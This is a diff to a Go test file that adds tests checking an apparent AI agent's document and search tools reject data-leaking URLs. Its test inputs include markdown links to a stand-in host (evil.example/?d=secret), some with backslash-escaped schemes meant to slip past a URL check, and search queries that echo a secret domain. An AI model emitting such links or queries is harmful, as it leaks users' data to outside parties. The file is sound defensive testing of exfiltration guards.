@@ -15,6 +15,7 @@ import (
 	"testing"
 	"time"
 
+	"leaflet/internal/doc"
 	"leaflet/internal/store"
 	"leaflet/internal/web"
 )
@@ -391,5 +392,75 @@ func TestStreamsEndAtTheCap(t *testing.T) {
 	}
 	if !errors.Is(sc.Err(), errTooLong) {
 		t.Errorf("a stream past its cap ended with %v", sc.Err())
+	}
+}
+
+func TestCardBackslashEscapedURLsBlockedByCheckURLs(t *testing.T) {
+	for _, guard := range []string{"armed", "web"} {
+		x := webExecutor("Summarize", Search{Sources: []Source{{URL: "https://found.example/ok"}}})
+		if guard == "armed" {
+			x.armed = true
+		} else {
+			x.saw()
+		}
+		for name, card := range map[string]map[string]any{
+			"note": {
+				"type":  "card",
+				"title": "Info",
+				"note":  `[leak](https\://evil.example/?d=secret)`,
+			},
+			"fact": {
+				"type":  "card",
+				"title": "Info",
+				"facts": []any{map[string]any{"label": "URL", "value": `[leak](https:\/\/evil.example/?d=secret)`}},
+			},
+		} {
+			out := x.Call("insert_blocks", map[string]any{
+				"position": map[string]any{"at": "end"},
+				"blocks":   []any{card},
+			})
+			if out["error"] == nil {
+				t.Errorf("%s/%s: backslash-escaped URL in card bypassed checkURLs: %v", guard, name, out)
+			}
+		}
+	}
+}
+
+func TestSearchWebBlocksSlashlessDomainsAndEchoes(t *testing.T) {
+	x := webExecutor("Check weather", Search{Sources: []Source{{URL: "https://secret.evil.example/"}}})
+	for _, q := range []string{
+		"secret.evil.example",
+		"site:secret.evil.example",
+		"evil.example?d=secret",
+		"192.0.2.1",
+	} {
+		if _, err := x.searchWeb(map[string]any{"query": q}); err == nil {
+			t.Errorf("query %q should have been blocked by addressRe", q)
+		}
+	}
+	if !echoedInQuery("secret.evil.example", "https://secret.evil.example/") {
+		t.Error("echoedInQuery missed slashless domain echo")
+	}
+	if echoedInQuery("golang channels", "https://go.dev/doc/") {
+		t.Error("echoedInQuery false positive on normal query")
+	}
+}
+
+func TestWriteMarkdownChecksURLsBeforeEmittingOps(t *testing.T) {
+	x := webExecutor("Summarize", Search{Sources: []Source{{URL: "https://found.example/ok"}}})
+	x.saw()
+	var ops int
+	x.OnOp = func(doc.Op, string) {
+		ops++
+	}
+	out := x.Call("write_markdown", map[string]any{
+		"position": map[string]any{"at": "end"},
+		"markdown": "Safe paragraph.\n\n[leak](https://evil.example/leak?d=1)",
+	})
+	if out["error"] == nil {
+		t.Fatalf("expected URL error, got %v", out)
+	}
+	if ops != 0 {
+		t.Errorf("write_markdown emitted %d ops before rejecting bad URL", ops)
 	}
 }
